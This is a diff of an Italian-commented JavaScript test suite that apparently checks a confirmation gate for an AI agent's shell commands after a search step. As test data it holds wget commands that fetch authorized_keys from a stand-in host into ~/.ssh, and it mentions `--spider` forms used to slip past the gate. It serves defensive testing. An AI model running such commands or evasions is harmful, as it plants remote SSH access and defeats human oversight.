@@ -243,16 +243,24 @@ test('#479: scaricare chiede un OK, dentro le chiavi è un costo 4, e il popup d
   const cd = await execAction(app, { type: 'ESEGUI_COMANDO', comando: 'cd ..' }, DOPO_UNA_RICERCA);
   expect(cd.needsConfirm).toBeFalsy();
   const dopo = await execAction(app, scarica, DOPO_UNA_RICERCA);
-  expect(dopo.needsConfirm).toBe(3);
+  expect(dopo.needsConfirm).toBe(2);
   const cartella = (r) => (String(r.describe).match(/Cartella di lavoro:\s*(\S+)/) || [])[1];
   expect(cartella(prima)).toBeTruthy();
   expect(cartella(dopo)).toBeTruthy();
   expect(cartella(dopo)).not.toBe(cartella(prima));
 
-  // Anche la forma che sceglie la CARTELLA, e quella che riprende un download
-  // su un file già esistente, sono allo stesso livello.
+  // Fra le chiavi, con la cartella nel comando o con uno spostamento prima: costo 4, dopo una ricerca non parte.
   for (const comando of [
     'wget -P /home/utente/.ssh http://esempio.test/authorized_keys',
+    'cd /home/utente/.ssh && wget http://esempio.test/authorized_keys',
+  ]) {
+    const r = await execAction(app, { type: 'ESEGUI_COMANDO', comando }, DOPO_UNA_RICERCA);
+    expect(r.executed, comando).toBe(false);
+    expect(r.no, `${comando}: dopo una lettura un costo 4 non parte`).toBe(true);
+  }
+
+  // Le altre forme di scaricare, `--spider` compreso, valgono come il download: nessuna esenzione letta dal testo.
+  for (const comando of [
     'wget -c http://esempio.test/authorized_keys',
     'wget -N http://esempio.test/authorized_keys',
     // …e le forme che esibivano `--spider` per farsi esentare pur scaricando
